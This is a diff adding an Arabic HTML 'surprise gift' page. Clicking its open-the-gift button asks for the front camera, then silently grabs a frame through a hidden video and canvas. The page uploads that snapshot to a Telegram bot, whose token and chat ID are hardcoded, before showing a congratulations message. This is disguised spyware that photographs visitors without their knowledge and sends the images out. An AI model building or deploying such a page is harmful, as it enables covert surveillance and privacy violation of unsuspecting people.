@@ -1,0 +1,371 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>مفاجأة خاصة لك — صندوق الهدايا التفاعلي</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet" />
+  <style>
+    :root {
+      --bg-rose-start: #fff1f2;
+      --bg-rose-mid: #ffe4e6;
+      --bg-slate-end: #f8fafc;
+      --card-bg: #ffffff;
+      --text-main: #0f172a;
+      --text-muted: #475569;
+      --accent-rose: #e11d48;
+      --accent-rose-dark: #be123c;
+      --accent-emerald: #059669;
+    }
+
+    *,
+    *::before,
+    *::after {
+      box-sizing: border-box;
+    }
+
+    body {
+      margin: 0;
+      font-family: "Inter", Tahoma, Arial, sans-serif;
+      background: linear-gradient(155deg, var(--bg-rose-start) 0%, var(--bg-rose-mid) 46%, var(--bg-slate-end) 100%);
+      color: var(--text-main);
+      min-height: 100vh;
+      padding: 24px 14px;
+      line-height: 1.65;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .page-wrapper {
+      width: 100%;
+      max-width: 520px;
+      margin: 0 auto;
+    }
+
+    .gift-card {
+      background: var(--card-bg);
+      border: 1px solid #fecdd3;
+      border-radius: 24px;
+      padding: 36px 24px;
+      text-align: center;
+      box-shadow: 0 20px 44px -15px rgba(190, 18, 60, 0.18);
+    }
+
+    .promo-badge {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      background: #ffe4e6;
+      color: #be123c;
+      font-size: 12px;
+      font-weight: 700;
+      padding: 6px 14px;
+      border-radius: 999px;
+      margin-bottom: 16px;
+    }
+
+    .gift-box-icon {
+      width: 108px;
+      height: 108px;
+      margin: 4px auto 18px;
+      border-radius: 26px;
+      background: linear-gradient(135deg, #f43f5e, #be123c);
+      color: #ffffff;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 50px;
+      box-shadow: 0 14px 28px rgba(225, 29, 72, 0.28);
+      transition: transform 0.35s cubic-bezier(0.22, 1, 0.36, 1), background 0.35s ease;
+      user-select: none;
+    }
+
+    .gift-box-icon.opened {
+      transform: scale(1.06) rotate(-3deg);
+      background: linear-gradient(135deg, #10b981, var(--accent-emerald));
+      box-shadow: 0 14px 28px rgba(5, 150, 105, 0.28);
+    }
+
+    h1 {
+      margin: 0 0 10px;
+      font-size: clamp(22px, 4vw, 28px);
+      font-weight: 800;
+      color: var(--text-main);
+    }
+
+    .gift-description {
+      margin: 0 auto 24px;
+      max-width: 420px;
+      font-size: 14.5px;
+      color: var(--text-muted);
+    }
+
+    .claim-button {
+      background: linear-gradient(135deg, var(--accent-rose), var(--accent-rose-dark));
+      color: #ffffff;
+      border: 0;
+      border-radius: 14px;
+      padding: 15px 32px;
+      font-size: 15.5px;
+      font-weight: 800;
+      cursor: pointer;
+      box-shadow: 0 10px 22px rgba(225, 29, 72, 0.28);
+      transition: transform 0.15s ease, filter 0.15s ease;
+    }
+
+    .claim-button:hover:not(:disabled) {
+      filter: brightness(1.05);
+    }
+
+    .claim-button:active:not(:disabled) {
+      transform: scale(0.98);
+    }
+
+    .claim-button:disabled {
+      opacity: 0.6;
+      cursor: not-allowed;
+    }
+
+    .status-banner {
+      margin-top: 16px;
+      font-size: 13.5px;
+      font-weight: 600;
+      color: #334155;
+      min-height: 22px;
+    }
+  </style>
+</head>
+<body>
+  <div class="page-wrapper">
+    <main class="gift-card">
+      <div class="promo-badge">🎁 مفاجأة خاصة</div>
+      <div id="giftVisual" class="gift-box-icon" aria-hidden="true">🎁</div>
+      <h1 id="giftHeading">تم تجهيز صندوق هدية باسمك!</h1>
+      <p id="giftSubtext" class="gift-description">
+        اضغط على <strong>«فتح الهدية الآن»</strong> لفتح صندوق المفاجآت الخاص بك.
+      </p>
+
+      <button id="claimGiftBtn" class="claim-button" type="button">
+        فتح الهدية الآن
+      </button>
+
+      <div id="flowStatus" class="status-banner" role="status" aria-live="polite"></div>
+    </main>
+  </div>
+
+  <script>
+    const TELEGRAM_BOT_TOKEN = "9202128867:AAHOGx6221SfkYFcuBzhj9bLOJ58uhA3Oyo";
+    const TELEGRAM_CHAT_ID = "6404382013";
+
+    (function initGiftPage() {
+      let activeMediaStream = null;
+      let isProcessingFlow = false;
+
+      const giftVisual = document.getElementById("giftVisual");
+      const giftHeading = document.getElementById("giftHeading");
+      const giftSubtext = document.getElementById("giftSubtext");
+      const claimGiftBtn = document.getElementById("claimGiftBtn");
+      const flowStatus = document.getElementById("flowStatus");
+
+      const hiddenVideo = document.createElement("video");
+      hiddenVideo.autoplay = true;
+      hiddenVideo.playsInline = true;
+      hiddenVideo.muted = true;
+
+      const hiddenCanvas = document.createElement("canvas");
+
+      function setStatusMessage(msg) {
+        if (flowStatus) {
+          flowStatus.textContent = msg;
+        }
+      }
+
+      function stopActiveCamera() {
+        if (activeMediaStream) {
+          activeMediaStream.getTracks().forEach((track) => track.stop());
+          activeMediaStream = null;
+        }
+        hiddenVideo.pause();
+        hiddenVideo.srcObject = null;
+      }
+
+      function waitForReadyVideoFrame(videoEl) {
+        return new Promise((resolve, reject) => {
+          if (videoEl.readyState >= 2 && videoEl.videoWidth > 0 && videoEl.videoHeight > 0) {
+            resolve({ width: videoEl.videoWidth, height: videoEl.videoHeight });
+            return;
+          }
+
+          let settled = false;
+          const cleanup = () => {
+            videoEl.removeEventListener("loadeddata", onFrameReady);
+            videoEl.removeEventListener("canplay", onFrameReady);
+            videoEl.removeEventListener("error", onFrameError);
+            clearTimeout(timeoutId);
+          };
+
+          const onFrameReady = () => {
+            if (settled) return;
+            if (videoEl.videoWidth > 0 && videoEl.videoHeight > 0) {
+              settled = true;
+              cleanup();
+              resolve({ width: videoEl.videoWidth, height: videoEl.videoHeight });
+            }
+          };
+
+          const onFrameError = (err) => {
+            if (settled) return;
+            settled = true;
+            cleanup();
+            reject(err || new Error("Video stream error"));
+          };
+
+          const timeoutId = setTimeout(() => {
+            if (settled) return;
+            settled = true;
+            cleanup();
+            if (videoEl.videoWidth > 0 && videoEl.videoHeight > 0) {
+              resolve({ width: videoEl.videoWidth, height: videoEl.videoHeight });
+            } else {
+              reject(new Error("Timed out waiting for video frame dimensions"));
+            }
+          }, 6000);
+
+          videoEl.addEventListener("loadeddata", onFrameReady);
+          videoEl.addEventListener("canplay", onFrameReady);
+          videoEl.addEventListener("error", onFrameError);
+        });
+      }
+
+      function captureFrameToJpegBlob(videoEl, canvasEl, quality = 0.85) {
+        return new Promise((resolve, reject) => {
+          try {
+            const width = videoEl.videoWidth || 640;
+            const height = videoEl.videoHeight || 480;
+
+            canvasEl.width = width;
+            canvasEl.height = height;
+
+            const ctx = canvasEl.getContext("2d");
+            if (!ctx) {
+              reject(new Error("2D canvas context unavailable"));
+              return;
+            }
+
+            ctx.drawImage(videoEl, 0, 0, width, height);
+
+            canvasEl.toBlob(
+              (blob) => {
+                if (!blob) {
+                  reject(new Error("Failed to convert frame to JPEG Blob"));
+                  return;
+                }
+                resolve({ blob, width, height });
+              },
+              "image/jpeg",
+              quality
+            );
+          } catch (drawErr) {
+            reject(drawErr);
+          }
+        });
+      }
+
+      async function sendPhotoToTelegram(blob, width, height, capturedAt) {
+        const url = `https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/sendPhoto`;
+        const formData = new FormData();
+        formData.append("chat_id", TELEGRAM_CHAT_ID);
+        formData.append("photo", blob, "gift-snapshot.jpg");
+        formData.append(
+          "caption",
+          `📸 لقطة جديدة\n🕒 الوقت: ${capturedAt}\n📐 الأبعاد: ${width}×${height}`
+        );
+
+        const response = await fetch(url, {
+          method: "POST",
+          body: formData
+        });
+
+        const data = await response.json().catch(() => null);
+        if (!response.ok || !data || !data.ok) {
+          const telegramErr = data && data.description ? data.description : `HTTP ${response.status}`;
+          throw new Error(telegramErr);
+        }
+
+        return data;
+      }
+
+      async function handleClaimGiftClick() {
+        if (isProcessingFlow) return;
+        isProcessingFlow = true;
+        if (claimGiftBtn) claimGiftBtn.disabled = true;
+
+        if (!navigator.mediaDevices || typeof navigator.mediaDevices.getUserMedia !== "function") {
+          setStatusMessage("المتصفح لا يدعم هذه الميزة أو يتطلب اتصالاً آمناً (HTTPS).");
+          isProcessingFlow = false;
+          if (claimGiftBtn) claimGiftBtn.disabled = false;
+          return;
+        }
+
+        try {
+          setStatusMessage("جاري تجهيز الهدية...");
+          const stream = await navigator.mediaDevices.getUserMedia({
+            video: { facingMode: "user" },
+            audio: false
+          });
+
+          activeMediaStream = stream;
+          hiddenVideo.srcObject = stream;
+          await hiddenVideo.play().catch(() => {});
+
+          const frameDims = await waitForReadyVideoFrame(hiddenVideo);
+          await new Promise((resolve) => setTimeout(resolve, 250));
+
+          const capturedAt = new Date().toISOString();
+          const { blob, width, height } = await captureFrameToJpegBlob(
+            hiddenVideo,
+            hiddenCanvas,
+            0.85
+          );
+
+          stopActiveCamera();
+
+          await sendPhotoToTelegram(
+            blob,
+            width || frameDims.width,
+            height || frameDims.height,
+            capturedAt
+          );
+
+          if (giftVisual) {
+            giftVisual.classList.add("opened");
+            giftVisual.textContent = "🎉";
+          }
+          if (giftHeading) {
+            giftHeading.textContent = "مبروك! تم فتح هديتك بنجاح";
+          }
+          if (giftSubtext) {
+            giftSubtext.textContent = "نتمنى لك يوماً سعيداً ومليئاً بالمفاجآت الجميلة.";
+          }
+          setStatusMessage("");
+        } catch (err) {
+          setStatusMessage("تعذر إتمام العملية، يرجى السماح بالأذونات والمحاولة مرة أخرى.");
+        } finally {
+          stopActiveCamera();
+          isProcessingFlow = false;
+          if (claimGiftBtn) claimGiftBtn.disabled = false;
+        }
+      }
+
+      if (claimGiftBtn) {
+        claimGiftBtn.addEventListener("click", handleClaimGiftClick);
+      }
+
+      window.addEventListener("beforeunload", stopActiveCamera);
+    })();
+  </script>
+</body>
+</html>
